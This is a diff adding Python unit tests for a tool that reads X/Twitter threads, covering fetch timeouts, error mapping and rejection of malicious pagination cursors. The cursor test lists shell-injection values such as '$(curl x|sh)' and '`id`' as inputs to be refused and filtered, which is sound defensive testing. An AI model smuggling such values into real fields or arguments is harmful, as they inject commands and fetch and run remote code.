@@ -6,6 +6,7 @@ import http.client
 import io
 import json
 import tempfile
+import time
 import unittest
 from contextlib import redirect_stderr, redirect_stdout
 from pathlib import Path
@@ -403,6 +404,48 @@ class TestP0Security(unittest.TestCase):
             code = x_thread.main(["https://x.com/a/status/1234567890", "--json"])
         self.assertEqual(code, 1)
         self.assertEqual(json.loads(out.getvalue())["error_code"], "INTERNAL_ERROR")
+
+    def test_fetch_json_slow_drip_kena_tenggat_total(self) -> None:
+        class _SlowResp(_FakeResp):
+            def read1(self, n=-1):
+                time.sleep(0.6)
+                return b'{"a": 1}'
+        opener = _FakeOpener(resp=_SlowResp([]))
+        start = time.monotonic()
+        with mock.patch("urllib.request.build_opener", return_value=opener), self.assertRaises(
+            x_core.FetchError
+        ) as ctx:
+            x_core.fetch_json("https://api.fxtwitter.com/x", timeout=0.15)
+        self.assertEqual(ctx.exception.code, "TIMEOUT")
+        self.assertLess(time.monotonic() - start, 0.5)
+
+    def test_fetch_json_value_error_jadi_network_error(self) -> None:
+        opener = _FakeOpener(exc=ValueError("timeout negatif"))
+        with mock.patch("urllib.request.build_opener", return_value=opener), self.assertRaises(
+            x_core.FetchError
+        ) as ctx:
+            x_core.fetch_json("https://api.fxtwitter.com/x", timeout=5)
+        self.assertEqual(ctx.exception.code, "NETWORK_ERROR")
+        with self.assertRaises(x_core.FetchError) as ctx:
+            x_core.fetch_json("https://api.fxtwitter.com/x", timeout=-1)
+        self.assertEqual(ctx.exception.code, "NETWORK_ERROR")
+
+    def test_cursor_jahat_ditolak_dan_next_cursor_disaring(self) -> None:
+        for jahat in ("$(curl x|sh)", "`id`", "a b", "a'b", 'a"b', "x" * 513):
+            with self.subTest(cursor=jahat), self.assertRaises(x_core.FetchError) as ctx:
+                x_core.read_replies("https://x.com/a/status/1234567890", cursor=jahat)
+            self.assertEqual(ctx.exception.code, "INVALID_CURSOR")
+        payload = {"status": None, "thread": [], "replies": [],
+                   "cursor": {"bottom": "$(curl x|sh)"}}
+        with mock.patch.object(x_core, "fetch_json", return_value=payload):
+            res = x_core.read_replies("https://x.com/a/status/1234567890")
+        self.assertIsNone(res["next_cursor"])
+        payload["cursor"] = {"bottom": "abc-DEF_123=/+%.:"}
+        with mock.patch.object(x_core, "fetch_json", return_value=payload):
+            res = x_core.read_replies("https://x.com/a/status/1234567890", cursor="abc-DEF_123")
+        self.assertEqual(res["next_cursor"], "abc-DEF_123=/+%.:")
+        self.assertNotIn("$(curl", x_core.format_replies_text(
+            {"replies": [], "total_in_page": 0, "next_cursor": "$(curl x|sh)"}))
 
 
 if __name__ == "__main__":
